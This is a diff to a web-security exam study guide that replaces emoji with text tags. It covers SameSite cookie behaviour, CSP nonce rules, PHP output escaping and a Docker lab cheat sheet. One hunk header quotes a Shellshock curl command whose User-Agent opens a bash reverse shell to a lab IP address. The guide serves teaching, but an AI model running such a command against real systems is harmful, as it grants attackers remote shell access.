@@ -2,7 +2,7 @@
 
 ---
 
-## ⏱️ 2-Hour Study Master Timeline
+## 2-Hour Study Master Timeline
 
 ```
 [00:00 - 00:25] ──► Block 1: Web Architecture, HTTP Mechanics & Same-Origin Policy (W01)
@@ -171,9 +171,9 @@ Set-Cookie: session_id=xyz123; SameSite=[Strict | Lax | None]; Path=/; HttpOnly
 
 | `SameSite` Mode | Cross-Site POST Requests | Cross-Site GET Requests (e.g., clicking link) | Cross-Site `<img>` GET Tags |
 | :--- | :--- | :--- | :--- |
-| **`Strict`** | ❌ **Blocked** (No cookie sent) | ❌ **Blocked** | ❌ **Blocked** |
-| **`Lax`** (Default) | ❌ **Blocked** | ✅ **Sent** (Top-level navigation) | ❌ **Blocked** |
-| **`None`** | ✅ **Sent** (Requires `Secure`) | ✅ **Sent** | ✅ **Sent** |
+| **`Strict`** | [FAILED] **Blocked** (No cookie sent) | [FAILED] **Blocked** | [FAILED] **Blocked** |
+| **`Lax`** (Default) | [FAILED] **Blocked** | [PASSED] **Sent** (Top-level navigation) | [FAILED] **Blocked** |
+| **`None`** | [PASSED] **Sent** (Requires `Secure`) | [PASSED] **Sent** | [PASSED] **Sent** |
 
 ---
 
@@ -254,13 +254,13 @@ Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-111-111-11
 ┌──────────────────────────────────────────────┬───────────────┬───────────────────────────────┐
 │ SCRIPT ELEMENT IN DOM                        │ RESULT        │ REASON                        │
 ├──────────────────────────────────────────────┼───────────────┼───────────────────────────────┤
-│ <script nonce="111-111-111">...</script>     │ ✅ EXECUTED   │ Nonce matches header exactly. │
-│ <script nonce="222-222-222">...</script>     │ ❌ BLOCKED    │ Nonce mismatch.               │
-│ <script>alert(1)</script> (No nonce)         │ ❌ BLOCKED    │ Inline scripts disallowed.    │
-│ <script src="script_area4.js"></script>      │ ✅ EXECUTED   │ Matches 'self' origin.        │
-│ <script src="http://example60.com/..."></script> ❌ BLOCKED  │ example60 not whitelisted.    │
-│ <script src="http://example70.com/..."></script> ✅ EXECUTED │ Matches *.example70.com.      │
-│ <button onclick="alert(1)">Click</button>    │ ❌ BLOCKED    │ Inline event handlers blocked.│
+│ <script nonce="111-111-111">...</script>     │ [PASSED] EXECUTED   │ Nonce matches header exactly. │
+│ <script nonce="222-222-222">...</script>     │ [FAILED] BLOCKED    │ Nonce mismatch.               │
+│ <script>alert(1)</script> (No nonce)         │ [FAILED] BLOCKED    │ Inline scripts disallowed.    │
+│ <script src="script_area4.js"></script>      │ [PASSED] EXECUTED   │ Matches 'self' origin.        │
+│ <script src="http://example60.com/..."></script> [FAILED] BLOCKED  │ example60 not whitelisted.    │
+│ <script src="http://example70.com/..."></script> [PASSED] EXECUTED │ Matches *.example70.com.      │
+│ <button onclick="alert(1)">Click</button>    │ [FAILED] BLOCKED    │ Inline event handlers blocked.│
 └──────────────────────────────────────────────┴───────────────┴───────────────────────────────┘
 ```
 
@@ -277,11 +277,11 @@ echo htmlspecialchars($_GET['q'], ENT_QUOTES, 'UTF-8');
 ```
 
 * `htmlspecialchars` converts:
-  * `<` ➔ `&lt;`
-  * `>` ➔ `&gt;`
-  * `&` ➔ `&amp;`
-  * `"` ➔ `&quot;`
-  * `'` ➔ `&#039;` (when `ENT_QUOTES` flag is supplied)
+  * `<` -> `&lt;`
+  * `>` -> `&gt;`
+  * `&` -> `&amp;`
+  * `"` -> `&quot;`
+  * `'` -> `&#039;` (when `ENT_QUOTES` flag is supplied)
 
 ---
 
@@ -470,7 +470,7 @@ curl.exe -H "User-Agent: () { :; }; /bin/bash -i >& /dev/tcp/10.9.0.1/9090 0>&1"
 
 ---
 
-## 🎯 Master MCQ Trap & Nuance Comparison Matrix
+## [TARGET] Master MCQ Trap & Nuance Comparison Matrix
 
 | Exam Question Focus | Common Distractor / False Option | Absolute Technical Truth |
 | :--- | :--- | :--- |
@@ -487,7 +487,7 @@ curl.exe -H "User-Agent: () { :; }; /bin/bash -i >& /dev/tcp/10.9.0.1/9090 0>&1"
 
 ---
 
-## 🛠️ Rapid Docker Diagnostic & CLI Cheat Sheet
+## Rapid Docker Diagnostic & CLI Cheat Sheet
 
 ```bash
 # Start lab in detached mode with forced image rebuild
